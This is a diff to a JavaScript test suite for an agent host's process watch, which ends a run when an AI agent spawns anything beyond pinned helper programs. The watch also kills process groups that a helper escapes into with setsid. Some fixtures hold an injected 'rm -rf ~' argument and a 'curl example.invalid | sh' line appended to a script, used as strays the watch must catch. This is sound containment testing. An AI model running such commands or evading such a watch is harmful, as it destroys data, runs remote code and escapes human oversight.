@@ -1,11 +1,12 @@
 // A recipe's helpers (recipe.helpers): the programs an agent starts to do its own work, each named by what starts it,
 // the real file it runs and its exact arguments, which the own-process watch under ownTools "refused" takes as the
 // agent's. Anything else below the agent still ends the run: a helper's child no entry names, a listed program with
-// other arguments, a copy of its program elsewhere, a script that is not the one pinned. A trip or a stop also ends the
-// process group a helper leads (one that calls setsid), which the agent's own group no longer holds.
+// other arguments, a copy of its program elsewhere or another file at its path, a script that is not the one pinned. A
+// trip, a stop or the agent's exit also ends every group a process below it was seen in (one that calls setsid), the
+// agent's own among them, once sure the group's id is still that group's, and takes a last look before it kills.
 import assert from 'node:assert/strict';
 import { spawn } from 'node:child_process';
-import { copyFileSync, existsSync, readdirSync, readFileSync, realpathSync, symlinkSync } from 'node:fs';
+import { copyFileSync, existsSync, mkdirSync, readdirSync, readFileSync, realpathSync, renameSync, symlinkSync, writeFileSync } from 'node:fs';
 import { createHash, randomBytes } from 'node:crypto';
 import { join } from 'node:path';
 import { test as nodeTest } from 'node:test';
@@ -16,7 +17,7 @@ const test = (name, options, fn) => (fn === undefined ? nodeTest(name, { timeout
 const LINUX = process.platform === 'linux' && existsSync(`/proc/${process.pid}/task/${process.pid}/children`);
 const sha = (text) => createHash('sha256').update(text, 'utf8').digest('hex');
 const { helpersAmong, resolveHelpers } = await import('../dist/host/own-helpers.js');
-const { endGroups, groupsLed, ownProcesses, strayOf, EXEC_GRACE_MS } = await import('../dist/host/own-processes.js');
+const { endBelow, endedSince, endGroups, groupsSeen, ownProcesses, readAgain, strayOf, EXEC_GRACE_MS } = await import('../dist/host/own-processes.js');
 
 // The recorded tree (fixtures/helper-tree.json) and the helper list that names it, as a recipe's module would write one
 // for the release it pins: the runtime's paths as installed, the scripts by their sha256.
@@ -41,13 +42,23 @@ const HELPERS = [
 /** The helpers as the adapter resolves them where the tree was recorded: the install's node a link to the host's Node,
  *  /bin/sh dash. */
 const REAL = { [NODE]: '/usr/local/bin/node', '/bin/sh': '/usr/bin/dash', '/usr/bin/env': '/usr/bin/env', '/usr/bin/cat': '/usr/bin/cat', '/usr/bin/git': '/usr/bin/git' };
-const RESOLVED = HELPERS.map((helper) => ({ ...helper, exe: REAL[helper.program] }));
+/** Each file the tree runs, by a device and inode of its own. */
+const INODES = new Map([...new Set(Object.values(REAL))].map((exe, i) => [exe, i + 1]));
+const fileAt = (exe) => (INODES.has(exe) ? { dev: 1, ino: INODES.get(exe) } : undefined);
+const RESOLVED = HELPERS.map((helper) => ({ ...helper, exe: REAL[helper.program], file: fileAt(REAL[helper.program]) }));
 const AGENT = TREE.agent;
 const WAY = new Set([AGENT]);
+/** What the watch reads again of a process, as `below` holds it (none changed since its walk), with `more` over it. */
+/** `below` as a walk reads it: each process's file by device and inode as its path's, unless it names its own. */
+const walked = (below) => below.map((p) => ('file' in p ? p : { ...p, file: fileAt(p.exe) }));
+/** What the watch reads again of a process: as `below` holds it (none changed since its walk), none ended, `more` over. */
+const readsOf = (below, more = {}) => ({ again: (pid) => walked(below).find((p) => p.pid === pid), ended: () => false, ...more });
+/** The helpers among `below`, as the watch matches them. */
+const among = (below, helpers = RESOLVED, reads = readsOf(below)) => helpersAmong(walked(below), WAY, AGENT, helpers, TREE.home, reads);
 /** The first process of `below` that is neither the agent's helper nor on its way, as the watch judges it. */
-const strayIn = (below, { helpers = RESOLVED, home = TREE.home, agent = AGENT } = {}) => {
-  const found = helpersAmong(below, new Set([agent]), agent, helpers, home);
-  return strayOf(below, new Set([agent]), (p) => found.has(p.pid));
+const strayIn = (below, { helpers = RESOLVED, home = TREE.home, agent = AGENT, reads = readsOf(below) } = {}) => {
+  const found = helpersAmong(walked(below), new Set([agent]), agent, helpers, home, reads);
+  return strayOf(walked(below), new Set([agent]), (p) => found.has(p.pid));
 };
 const byPid = (pid) => TREE.processes.find((p) => p.pid === pid);
 const DAEMON = TREE.processes.find((p) => p.argv[0] === NODE && p.argv.includes('--listen'));
@@ -94,8 +105,8 @@ test('recipeProblems names each way a helper list is malformed', () => {
 });
 
 test('helpersAmong: every process of the recorded tree is the helper its entry names, so nothing is a stray', () => {
-  const found = helpersAmong(TREE.processes, WAY, AGENT, RESOLVED, TREE.home);
-  assert.deepEqual(Object.fromEntries([...found].map(([pid, name]) => [pid, name])), { 4101: 'probe', 4102: 'supervisor', 4103: 'daemon', 4104: 'watchdog', 4105: 'pipe', 4106: 'git-top', 4107: 'git-head' });
+  const found = among(TREE.processes);
+  assert.deepEqual(Object.fromEntries(found), { 4101: ['probe'], 4102: ['supervisor'], 4103: ['daemon'], 4104: ['watchdog'], 4105: ['pipe'], 4106: ['git-top'], 4107: ['git-head'] });
   assert.equal(strayIn(TREE.processes), undefined);
 });
 
@@ -104,9 +115,32 @@ test('helpersAmong: the watchdog read while env runs, before it execs the shell 
   // Read before the shell started its pipe.
   const before = swap(WATCH.pid, () => env).filter((p) => p.pid !== 4105);
   assert.equal(strayIn(before), undefined);
-  assert.equal(helpersAmong(before, WAY, AGENT, RESOLVED, TREE.home).get(WATCH.pid), 'watchdog-env');
-  // The pipe's parent is the shell: under env it is no helper's child.
+  assert.deepEqual(among(before).get(WATCH.pid), ['watchdog-env']);
+  // The pipe's parent is the shell: under env, read again as env still, it is no helper's child.
   assert.equal(strayIn(swap(WATCH.pid, () => env))?.pid, 4105);
+});
+
+test('helpersAmong: the watchdog read as env, its pipe read after env exec\'d the shell, is the helper it is once the parent is read again', () => {
+  const env = { ...WATCH, exe: '/usr/bin/env', argv: ['env', '-i', `socket=${TREE.home}/.agent/agent-host/daemon-${AGENT}.sock`, `remove_after_exit=${SUPER.argv[5]}`, 'stop_bound=99', `child=${DAEMON.pid}`, `group=${SUPER.pid}`, '/bin/sh', '-c', WATCHDOG] };
+  // The shell as it is now, read again.
+  const again = (pid) => walked(pid === WATCH.pid ? [WATCH] : TREE.processes).find((p) => p.pid === pid);
+  // The walk read its path and arguments as env, and its file after the exec, the shell's: it is read again.
+  const midRead = swap(WATCH.pid, () => ({ ...env, file: fileAt(REAL['/bin/sh']) }));
+  // The walk read it whole as env, and its child, the pipe the shell started, after the exec: the parent is read again.
+  const whole = swap(WATCH.pid, () => env);
+  for (const [raced, what] of [[midRead, 'its own file read after the exec'], [whole, 'its child read after the exec']]) {
+    const reads = readsOf(raced, { again });
+    assert.equal(strayIn(raced, { reads }), undefined, what);
+    assert.deepEqual([4104, 4105].map((pid) => among(raced, RESOLVED, reads).get(pid)), [['watchdog'], ['pipe']], what);
+  }
+});
+
+test('helpersAmong: a process that two entries both match is each of them, and a child either names is a helper', () => {
+  // Two entries for the watchdog shell, the first not the one the pipe names as its parent.
+  const at = RESOLVED.findIndex((h) => h.name === 'watchdog');
+  const helpers = [...RESOLVED.slice(0, at), { ...RESOLVED[at], name: 'watchdog-early' }, ...RESOLVED.slice(at)];
+  assert.equal(strayIn(TREE.processes, { helpers }), undefined);
+  assert.deepEqual(among(TREE.processes, helpers).get(WATCH.pid), ['watchdog-early', 'watchdog']);
 });
 
 test('a helper\'s child that no entry names under it is a stray: a login shell the daemon starts (its shell tool)', () => {
@@ -128,7 +162,7 @@ test('a listed program with other arguments is a stray: one argument more, one c
   const env = { ...WATCH, exe: '/usr/bin/env', argv: ['env', '-i', `socket=${TREE.home}/.agent/agent-host/daemon-${AGENT}.sock`, `remove_after_exit=${settings}`, 'stop_bound=99', 'child=12; rm -rf ~', `group=${SUPER.pid}`, '/bin/sh', '-c', WATCHDOG] };
   assert.equal(strayIn(swap(WATCH.pid, () => env))?.pid, WATCH.pid, 'words where a number goes');
   // The holes are this start's: another HOME, or the pid of a process that is not the agent, is not the helper.
-  assert.equal(strayIn(TREE.processes, { home: '/srv/run/s2/home' })?.pid, SUPER.pid, 'another start\'s HOME');
+  assert.equal(strayIn(TREE.processes, { home: '/srv/run/s2/h' })?.pid, SUPER.pid, 'another start\'s HOME');
   assert.equal(strayIn(swap(DAEMON.pid, (p) => ({ argv: p.argv.map((a) => (a === `/proc/${AGENT}/exe` ? '/proc/1/exe' : a)) })))?.pid, DAEMON.pid, 'another pid where the agent\'s goes');
 });
 
@@ -139,16 +173,69 @@ test('the rest of the supervisor\'s arguments must be the daemon\'s: a superviso
 });
 
 test('a copy of a helper\'s program at another path is a stray, whatever its arguments', () => {
-  assert.equal(strayIn(swap(4105, () => ({ exe: '/srv/run/s1/home/cat' })))?.pid, 4105);
+  assert.equal(strayIn(swap(4105, () => ({ exe: '/srv/run/s1/h/cat' })))?.pid, 4105);
   assert.equal(strayIn(swap(DAEMON.pid, () => ({ exe: `${RT}/node/bin/node` })))?.pid, DAEMON.pid, 'the install\'s own file, where the link points elsewhere');
   // A helper whose program is not on this host resolves to nothing, and no process is taken for it.
-  assert.equal(strayIn(TREE.processes, { helpers: RESOLVED.map((h) => (h.name === 'pipe' ? { ...h, exe: undefined } : h)) })?.pid, 4105);
+  assert.equal(strayIn(TREE.processes, { helpers: RESOLVED.map((h) => (h.name === 'pipe' ? { ...h, exe: undefined, file: undefined } : h)) })?.pid, 4105);
+  // Another file at the program's path (another inode), or one whose file cannot be read, is not it either.
+  assert.equal(strayIn(swap(DAEMON.pid, () => ({ file: { dev: 1, ino: 99 } })))?.pid, DAEMON.pid, 'another inode');
+  assert.equal(strayIn(swap(DAEMON.pid, () => ({ file: undefined })))?.pid, DAEMON.pid, 'its file unreadable, and it still runs');
+});
+
+/** A /proc whose stat files `now` holds (pid to [group, start]), every other read failing, and its pid list. */
+const procAt = (proc, now) => ({
+  proc,
+  read: (path) => {
+    const [pid, file] = path.slice(proc.length + 1).split('/');
+    if (file === 'stat' && now[pid]) return `${pid} (sh) S 1 ${now[pid][0]} ${now[pid][0]} 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 ${now[pid][1]} 0 0`;
+    if (file === 'cmdline' && now[pid]) return 'sleep\0';
+    throw Object.assign(new Error('ENOENT'), { code: 'ENOENT' });
+  },
+  list: () => Object.keys(now).map(Number),
+});
+
+test('a helper that ended while the walk read it (a short git), its file not read, is judged without it; one that still runs is no helper', () => {
+  const git = byPid(4107);
+  const unread = swap(git.pid, () => ({ file: undefined }));
+  assert.equal(strayIn(unread, { reads: readsOf(unread, { ended: (pid) => pid === git.pid }) }), undefined, 'ended');
+  assert.equal(strayIn(unread)?.pid, git.pid, 'still runs');
+  // Ended, read from /proc: gone, its pid another's, or a zombie; one whose start was not read cannot be told.
+  const proc = scratch();
+  const at = (state, start) => (path) => {
+    if (path === join(proc, '50', 'stat') && state) return `50 (git) ${state} 1 50 50 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 ${start} 0 0`;
+    throw Object.assign(new Error('ENOENT'), { code: 'ENOENT' });
+  };
+  assert.deepEqual([at('S', 700), at('Z', 700), at('S', 900), at()].map((read) => endedSince(50, 700, proc, read)), [false, true, true, true]);
+  assert.equal(endedSince(50, undefined, proc, at()), false);
+  // Read again (an exec in the same pid): only while it is the process the walk read, by its start.
+  const { read } = procAt(proc, { 50: [50, 700] });
+  assert.deepEqual([700, 699, undefined].map((start) => readAgain(50, start, proc, read)?.argv), [['sleep'], undefined, undefined]);
+});
+
+test('a helper\'s program replaced at its path after the adapter resolved it is no helper: its process runs another file', { skip: (!LINUX && 'reads /proc (Linux)') || (!existsSync('/bin/sleep') && 'needs /bin/sleep') }, async (t) => {
+  const dir = scratch();
+  const program = join(dir, 'sleep');
+  copyFileSync(realpathSync('/bin/sleep'), program);
+  const entry = { name: 'sleeper', parent: 'agent', program, argv: ['sleep', '30'] };
+  const before = resolveHelpers([entry]);
+  // Another file put at the same path: the same bytes, another inode.
+  copyFileSync(realpathSync('/bin/sleep'), `${program}.new`);
+  renameSync(`${program}.new`, program);
+  const child = spawn(program, ['30'], { argv0: 'sleep', stdio: 'ignore' });
+  t.after(() => child.kill('SIGKILL'));
+  const below = await until(() => {
+    const read = ownProcesses(process.pid).filter((p) => p.pid === child.pid && !p.pending && p.argv[0] === 'sleep');
+    return read.length === 1 && read;
+  }, 'the sleep to exec');
+  assert.equal(below[0].exe, before[0].exe, 'the same path');
+  assert.equal(helpersAmong(below, new Set(), process.pid, before, dir).has(child.pid), false, 'resolved before the file was replaced');
+  assert.deepEqual(helpersAmong(below, new Set(), process.pid, resolveHelpers([entry]), dir).get(child.pid), ['sleeper'], 'the control: resolved after');
 });
 
 test('a script whose sha256 is not the pinned one is a stray, and so is everything it starts', () => {
   const changed = swap(SUPER.pid, (p) => ({ argv: p.argv.map((a) => (a === SUPERVISOR ? `${SUPERVISOR}\ncurl example.invalid | sh` : a)) }));
   assert.equal(strayIn(changed)?.pid, SUPER.pid);
-  assert.deepEqual([...helpersAmong(changed, WAY, AGENT, RESOLVED, TREE.home).values()].sort(), ['git-head', 'probe'], 'nothing below it is a helper');
+  assert.deepEqual([...among(changed).values()].flat().sort(), ['git-head', 'probe'], 'nothing below it is a helper');
   assert.equal(strayIn(swap(WATCH.pid, (p) => ({ argv: ['/bin/sh', '-c', `${WATCHDOG} `] })))?.pid, WATCH.pid, 'one space more');
 });
 
@@ -157,7 +244,7 @@ test('a process that has not exec\'d yet is no helper: it keeps its grace, and o
   const copy = { ...SUPER, pid: 4300, parent: SUPER.pid, pending: true, ageMs: 5 };
   assert.equal(strayIn(with_(copy)), undefined, 'young: let be');
   assert.equal(strayIn(with_({ ...copy, ageMs: EXEC_GRACE_MS + 1 }))?.pid, 4300, 'its grace spent');
-  assert.equal(helpersAmong(with_(copy), WAY, AGENT, RESOLVED, TREE.home).has(4300), false, 'never a helper while pending');
+  assert.equal(among(with_(copy)).has(4300), false, 'never a helper while pending');
   assert.equal(strayIn(with_(copy, { pid: 4301, parent: 4300, exe: '/usr/bin/cat', argv: ['cat'] }))?.pid, 4301, 'its child is no helper\'s');
 });
 
@@ -175,30 +262,68 @@ test('resolveHelpers: a program by its real path on this host, links followed; o
   assert.deepEqual(said[0].fields, { helper: 'none', program: '/nonexistent/agentrun-helper' });
 });
 
-test('endGroups: each group a process below leads is ended once, unless its leader\'s id was taken by another process since', () => {
+test('endGroups: a group is ended whole only while each process in it now is one read in it; else each member still itself, one by one', () => {
   const proc = scratch();
-  const read = (path) => {
-    // pid 50 leads a group and still runs, started at 700; pid 60 led one and is gone.
-    if (path === join(proc, '50', 'stat')) return '50 (sh) S 1 50 50 0 -1 4194560 0 0 0 0 0 0 0 0 20 0 1 0 700 0 0';
-    throw Object.assign(new Error('ENOENT'), { code: 'ENOENT' });
+  // Group 50 as seen: 50 (started at 700) and 51 (started at 710) read in it.
+  const ended = (now, groups = new Map([[50, new Map([[50, 700], [51, 710]])]])) => {
+    const killed = [];
+    endGroups(groups, { ...procAt(proc, now), kill: (pid, signal) => killed.push([pid, signal]) });
+    assert.equal(groups.size, 0, 'each once');
+    return killed;
   };
-  const killed = [];
-  const kill = (pid, signal) => killed.push([pid, signal]);
-  const groups = new Map([[50, 700], [60, 900]]);
-  endGroups(groups, { proc, read, kill });
-  assert.deepEqual(killed, [[-50, 'SIGKILL'], [-60, 'SIGKILL']], 'the leader that runs, and the group whose leader ended');
-  assert.equal(groups.size, 0, 'each once');
-  killed.length = 0;
-  endGroups(new Map([[50, 701]]), { proc, read, kill });
-  assert.deepEqual(killed, [], 'pid 50 is another process now: not its group');
-  endGroups(new Map([[1, 1], [process.pid, 1]]), { proc, read, kill });
-  assert.deepEqual(killed, [], 'never init\'s group, nor this process\'s');
-  const seen = new Map();
-  groupsLed([{ pid: 70, parent: 1, argv: ['x'], group: 70, start: 5 }, { pid: 71, parent: 70, argv: ['y'], group: 70, start: 6 }, { pid: 72, parent: 1, argv: ['z'], group: 72 }], seen);
-  assert.deepEqual([...seen], [[70, 5]], 'only a leader read with its start');
+  assert.deepEqual(ended({ 50: [50, 700], 51: [50, 710] }), [[-50, 'SIGKILL']], 'both run, in it still');
+  assert.deepEqual(ended({ 51: [50, 710] }), [[-50, 'SIGKILL']], 'its leader ended, a member in it still');
+  assert.deepEqual(ended({ 50: [50, 900], 52: [50, 910] }), [], 'the id reused: another leader at 50, another process in its group');
+  assert.deepEqual(ended({ 52: [50, 910] }), [], 'the id reused, its new leader gone: a process no one read is in it');
+  assert.deepEqual(ended({ 50: [50, 700], 51: [50, 710], 60: [50, 950] }), [[50, 'SIGKILL'], [51, 'SIGKILL']], 'a process never read below the launch in it: ours one by one, never the group');
+  assert.deepEqual(ended({ 51: [51, 710] }), [[51, 'SIGKILL']], 'its member left for a group of its own: it alone');
+  assert.deepEqual(ended({ 1: [1, 1] }, new Map([[1, new Map([[1, 1]])], [process.pid, new Map([[process.pid, 1]])]])), [], 'never init\'s group, nor this process\'s');
+  // groupsSeen: every group a process read is in, each process a member with its start; one no longer read and ended is
+  // dropped, and so is a group with none left.
+  const { read } = procAt(proc, {});
+  const groups = new Map();
+  groupsSeen([{ pid: 70, parent: 1, argv: ['x'], group: 70, start: 5 }, { pid: 71, parent: 70, argv: ['y'], group: 70, start: 6 }, { pid: 72, parent: 1, argv: ['z'], group: 72 }], groups, { proc, read });
+  assert.deepEqual([...groups].map(([id, members]) => [id, [...members]]), [[70, [[70, 5], [71, 6]]]], 'a process read with no start is no member');
+  groupsSeen([{ pid: 71, parent: 1, argv: ['y'], group: 70, start: 6 }], groups, { proc, read });
+  assert.deepEqual([...groups.get(70)], [[71, 6]], 'its leader, ended, dropped; its member kept');
+  groupsSeen([], groups, procAt(proc, { 71: [70, 6] }));
+  assert.deepEqual([...groups.get(70)], [[71, 6]], 'a member no walk reaches, still the process read, kept');
+  groupsSeen([], groups, { proc, read });
+  assert.equal(groups.size, 0, 'a group with no member left goes');
 });
 
-test('groupsLed and endGroups on this host: a process in a session of its own and its child are read as its group, and ended', { skip: !LINUX && 'reads /proc (Linux)' }, async (t) => {
+test('endBelow: each process below is stopped and killed, its start read as it is signalled; a signal or a read that fails leaves none stopped', () => {
+  const proc = scratch();
+  // The launch, 100 (started at 10), and below it 101, 102, 103, all in its group.
+  mkdirSync(join(proc, '100', 'task', '100'), { recursive: true });
+  writeFileSync(join(proc, '100', 'task', '100', 'children'), '101 102 103');
+  const now = { 100: [100, 10], 101: [100, 11], 102: [100, 12], 103: [100, 13] };
+  const run = (more = {}) => {
+    const sent = [];
+    const kill = (pid, signal) => {
+      sent.push([pid, signal]);
+      if (pid === 102) throw Object.assign(new Error('EPERM'), { code: 'EPERM' });
+    };
+    let thrown;
+    try {
+      endBelow(100, 10, new Map([[100, new Map([[100, 10]])]]), { ...procAt(proc, now), kill, ...more });
+    } catch (error) {
+      thrown = error;
+    }
+    return { sent, thrown };
+  };
+  const { sent } = run();
+  assert.deepEqual(sent.filter(([, s]) => s === 'SIGSTOP').map(([pid]) => pid), [100, 101, 102, 103], 'the launch first, then each below');
+  assert.deepEqual(sent.filter(([, s]) => s === 'SIGKILL').map(([pid]) => pid), [-100, 100, 101, 102, 103], 'the group whole (each in it read), then each stopped, 102\'s failure aside');
+  // endGroups throws (the pid list cannot be read): every process stopped is killed all the same.
+  const failed = run({ list: () => { throw new Error('EIO'); } });
+  assert.match(String(failed.thrown), /EIO/);
+  assert.deepEqual(failed.sent.filter(([, s]) => s === 'SIGKILL').map(([pid]) => pid), [100, 101, 102, 103], 'none left stopped');
+  // A launch that is no longer the process started (its pid another's) is not stopped, nor walked below.
+  assert.deepEqual(run({ read: procAt(proc, { ...now, 100: [100, 99] }).read }).sent, [], 'its start differs');
+});
+
+test('groupsSeen and endGroups on this host: a process in a session of its own and its child are read as its group, and ended', { skip: !LINUX && 'reads /proc (Linux)' }, async (t) => {
   const tag = `agentrun-test-group-${randomBytes(6).toString('hex')}`;
   const leader = spawn('/bin/sh', ['-c', 'sleep 30 & wait', tag], { detached: true, stdio: 'ignore' });
   t.after(() => {
@@ -212,7 +337,7 @@ test('groupsLed and endGroups on this host: a process in a session of its own an
   }, 'the leader and its child');
   assert.ok(below.every((p) => p.group === leader.pid), JSON.stringify(below));
   const groups = new Map();
-  groupsLed(below, groups);
+  groupsSeen(below, groups);
   assert.deepEqual([...groups.keys()], [leader.pid]);
   const child = below.find((p) => p.pid !== leader.pid).pid;
   endGroups(groups);
@@ -328,3 +453,67 @@ for (const copied of [true, false]) {
     }
   });
 }
+
+/** The session (field 6 of /proc/<pid>/stat) `pid` is in; undefined when it cannot be read. */
+function sessionOf(pid) {
+  try {
+    return Number(readFileSync(`/proc/${pid}/stat`, 'utf8').replace(/^.*\) /s, '').split(' ')[3]);
+  } catch {
+    return undefined;
+  }
+}
+
+test('(ownTools refused, helpers) a helper that leaves for a session of its own right before the drive stops, no look between, is ended with the run', { skip: skip || (!existsSync('/usr/bin/setsid') && 'needs /usr/bin/setsid') }, async (t) => {
+  const dir = scratch();
+  const pidFile = join(dir, 'late.pid');
+  const go = join(dir, 'late.go');
+  // In the agent's group until `go` shows, then in a session of its own, in the same pid.
+  const script = 'echo $$ > "$1"; while [ ! -e "$2" ]; do sleep 0.01; done; exec setsid sleep 30';
+  const helpers = [
+    { name: 'late-sh', parent: 'agent', program: '/bin/sh', argv: ['/bin/sh', '-c', { sha256: sha(script) }, 'agentrun-test-late', pidFile, go] },
+    { name: 'tick', parent: 'late-sh', program: SLEEP, argv: ['sleep', '0.01'] },
+    { name: 'late-setsid', parent: 'agent', program: '/usr/bin/setsid', argv: ['setsid', 'sleep', '30'] },
+    { name: 'late', parent: 'agent', program: SLEEP, argv: ['sleep', '30'] },
+  ];
+  const recipe = fakeRecipe(dir, { script: [{ native: 'other', title: 'a helper', input: {}, spawn: ['/bin/sh', '-c', script, 'agentrun-test-late', pidFile, go], spawnWaitMs: 500 }, { say: 'after' }], style: 'antigravity', askNative: [] }, { ...REFUSED, helpers });
+  const { session, stop } = await openSession(t, recipe, { tools: [tool('lookup', () => 'found')] });
+  await session.send('go');
+  const end = await ended(session);
+  assert.equal(end.status, 'completed', end.error);
+  const pid = await until(() => existsSync(pidFile) && Number(readFileSync(pidFile, 'utf8')), 'the helper\'s pid');
+  t.after(() => {
+    try {
+      process.kill(pid, 'SIGKILL');
+    } catch {}
+  });
+  // This thread holds the event loop from `go` to the stop, so no look of the watch runs between them.
+  writeFileSync(go, '');
+  const by = Date.now() + 10_000;
+  while (sessionOf(pid) !== pid && Date.now() < by);
+  assert.equal(sessionOf(pid), pid, 'in a session of its own');
+  stop(new Error('done'));
+  await until(() => gone(pid), 'the helper to end with the drive');
+});
+
+test('(ownTools refused, helpers) an agent that exits first leaves no helper in its own group: the group is ended, its member read in it', { skip }, async (t) => {
+  const dir = scratch();
+  const pidFile = join(dir, 'kept.pid');
+  const script = 'echo $$ > "$1"; exec sleep 30';
+  const helpers = [
+    { name: 'kept-sh', parent: 'agent', program: '/bin/sh', argv: ['/bin/sh', '-c', { sha256: sha(script) }, 'agentrun-test-kept', pidFile] },
+    { name: 'kept', parent: 'agent', program: SLEEP, argv: ['sleep', '30'] },
+  ];
+  const recipe = fakeRecipe(dir, { script: [{ native: 'other', title: 'a helper', input: {}, spawn: ['/bin/sh', '-c', script, 'agentrun-test-kept', pidFile], spawnWaitMs: 1_000 }, { lastWords: 'bye', afterMs: 50 }], style: 'antigravity', askNative: [] }, { ...REFUSED, helpers });
+  const { session } = await openSession(t, recipe, { tools: [tool('lookup', () => 'found')] });
+  const pid = () => Number(readFileSync(pidFile, 'utf8'));
+  t.after(() => {
+    try {
+      process.kill(pid(), 'SIGKILL');
+    } catch {}
+  });
+  await session.send('go');
+  await ended(session);
+  const agent = fakeEvents(recipe).find((e) => e.type === 'spawned').pid;
+  assert.ok(gone(agent), 'the agent ended');
+  await until(() => gone(pid()), 'its helper, left in its group, to end');
+});
